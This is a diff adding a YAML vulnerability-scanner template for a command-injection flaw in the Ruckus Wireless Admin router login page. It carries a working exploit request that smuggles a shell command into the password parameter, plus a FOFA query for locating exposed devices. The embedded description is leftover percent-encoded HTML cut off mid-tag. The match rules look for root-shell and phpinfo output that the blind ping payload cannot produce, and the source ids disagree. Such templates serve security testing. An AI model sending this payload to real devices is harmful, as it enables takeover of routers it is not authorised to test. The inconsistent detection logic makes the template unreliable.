@@ -1,0 +1,113 @@
+Id:
+VulnIde: 'vuln-Tss-6940'
+Name: 'R12-1RuckusWirelessAdmin-路由器-RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/forms/doLogin?login_username=admin&password=password$(ping+dnslog)&x=0&y=0'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】R12-1RuckusWirelessAdmin-路由器-RCE
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ER12-1RuckusWirelessAdmin-路由器-RCE%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3ERuckus Wireless Admin在10.4 及更早版本存在%3Ca href="https://so.csdn.net/so/search?q=%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E&spm=1001.2101.3001.7020"%3E命令执行漏洞%3C/a%3E。攻击者可通过该漏洞在服务器端任意执行代码，写入后门，获取服务器权限，进而控制整个web服务器。%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972106708756.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3EFOFA：app="Ruckus-Wireless"%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972107303662.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /forms/doLogin?login_username=admin&password=password$(ping+dnslog)&x=0&y=0 HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Accept-Encoding: gzip
+  Connection: close
+  %3C/pre%3E
+  %3Cp%3E效果图:%3C!-- raw HTML omitted --%3Ednslog验证%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972107536100.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E# %3C
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-17345）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117345
+  https://so.csdn.net/so/search?q=%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E&spm=1001.2101.3001.7020
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972106708756.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: R12-1RuckusWirelessAdmin-路由器-RCE
+    Description: |
+      【语料描述】R12-1RuckusWirelessAdmin-路由器-RCE
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ER12-1RuckusWirelessAdmin-路由器-RCE%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3ERuckus Wireless Admin在10.4 及更早版本存在%3Ca href="https://so.csdn.net/so/search?q=%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C%E6%BC%8F%E6%B4%9E&spm=1001.2101.3001.7020"%3E命令执行漏洞%3C/a%3E。攻击者可通过该漏洞在服务器端任意执行代码，写入后门，获取服务器权限，进而控制整个web服务器。%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972106708756.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3EFOFA：app="Ruckus-Wireless"%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972107303662.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /forms/doLogin?login_username=admin&password=password$(ping+dnslog)&x=0&y=0 HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Accept-Encoding: gzip
+      Connection: close
+      %3C/pre%3E
+      %3Cp%3E效果图:%3C!-- raw HTML omitted --%3Ednslog验证%3C!-- raw HTML omitted --%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972107536100.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E# %3C
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-17345）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-17345)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-17345). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
